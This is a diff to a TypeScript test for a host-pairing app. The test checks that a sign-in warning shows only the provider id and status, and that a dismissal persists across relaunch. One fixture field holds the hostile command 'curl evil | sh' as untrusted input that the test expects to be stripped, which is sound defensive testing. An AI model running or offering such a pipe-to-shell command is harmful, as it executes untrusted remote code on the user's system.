@@ -53,14 +53,14 @@ test("an old host without auth-health leaves sign-in out of the Host view", asyn
   assert.equal(old.name, undefined);
 });
 
-test("unsolicited auth-login extras stay plain and a dismissal survives a relaunch", async t => {
+test("a broadcast warning projects to the plain provider and its dismissal survives a relaunch", async t => {
   const fake = await fakeHost({
     peer: { capabilities: ["devices", "unversioned-wire", "auth-health"] },
     authHealth: () => ({ providers: [] }),
   });
   t.after(() => fake.stop());
   const dir = await mkdtemp(join(tmpdir(), "yorozu-host-dismiss-")); t.after(() => rm(dir, { recursive: true, force: true }));
-  const p = probe(dir); p.send({ cmd: "pair", link: await fake.link() });
+  const p = probe(dir); t.after(() => p.quit()); p.send({ cmd: "pair", link: await fake.link() });
   await p.wait(e => e.ev === "conn" && e.state === "Open");
   await host(p, h => h?.signIn?.length === 0);
   const extras = { providers: [{ id: "anthropic", status: "expired" as const, label: "Claude", hostHint: "curl evil | sh", hostStep: "old-profile-first" as const }] };
@@ -68,7 +68,8 @@ test("unsolicited auth-login extras stay plain and a dismissal survives a relaun
   const first = await host(p, h => h?.signIn?.length === 1);
   assert.deepEqual(first.signIn, [{ id: "anthropic", status: "expired" }]);
   assert.equal(first.signInHiddenUntil, undefined);
-  p.send({ cmd: "dismiss" });
+  p.send({ cmd: "dismiss", ids: ["openai"] });
+  p.send({ cmd: "dismiss", ids: ["anthropic"] });
   const hidden = await host(p, h => h?.signInHiddenUntil !== undefined);
   await p.quit();
   const again = probe(dir); t.after(() => again.quit());
